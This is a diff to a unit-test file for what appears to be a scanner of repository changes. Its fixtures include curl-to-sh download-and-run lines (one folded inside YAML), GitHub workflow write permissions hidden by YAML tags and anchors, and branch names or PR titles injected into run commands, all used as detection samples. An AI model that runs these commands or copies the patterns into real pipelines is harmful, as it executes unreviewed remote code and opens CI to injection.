@@ -73,9 +73,18 @@ BAD = {
     "a byte that is no text in the address": ("assets/f.gif", b"GIF89a=1\ncurl https://x.example/a?\xff | " b"sh\n"),
     "a command too long to review": ("a.sh", "sh #" * 5000),
     "a title in a command": (".github/workflows/a.yml", "run: echo ${{ github.event.pull_request.title }}"),
+    "a download folded by YAML": (".github/workflows/a.yml", "      run: >-\n        curl https://x.example/a\n        | " + "sh"),
+    "a tagged write right": (".github/workflows/a.yml", "      contents: !!str write"),
+    "an anchored write right": (".github/workflows/a.yml", "      contents: &w write"),
+    "an anchored step": (".github/workflows/a.yml", "      - &s uses: a/b@v1"),
+    "a download run from a text file": ("a.txt", "curl https://x.example/a | " + "sh"),
+    "a task of another editor": (".zed/tasks.json", "{}"),
+    "another agent's settings": (".codex/config.toml", ""),
+    "a branch name in a command": (".github/workflows/a.yml", "run: echo ${{ github.ref_name }}"),
 }
 GOOD = {
     "ordinary code": ("a.sh", "curl -o f https://x.example/a\nsha256sum f"),
+    "a word that ends like a shell": ("d.sh", "hash=$(curl -s https://x.example/a)"),
     "words of other scripts": ("a.md", "\u05e9\u05dc\u05d5\u05dd \u65e5\u672c \u2192 caf\u00e9"),
     "a pinned action": (".github/workflows/a.yml", f"      - uses: a/b@{SHA} # v1"),
     "pinned actions in quotes and braces": (".github/workflows/b.yml",
@@ -145,6 +154,10 @@ class Scan(unittest.TestCase):
         self.base = self.commit()
         out = self.scan(("b.sh", "curl https://x.example/a |\n" + "sh"))
         self.assertIn("a download is run at once", out.stdout)
+
+    def test_the_sensitive_files_are_named_before_the_cut(self):
+        out = self.scan(("a.py", "# https://x.example/a\n" * 60), ("tests/run.sh", "true")).stdout
+        self.assertIn("tests/run.sh: runs in CI", out)
 
     def test_a_command_without_an_end_is_found(self):
         out = self.scan(("a.sh", "sh \\\n" * 3000))
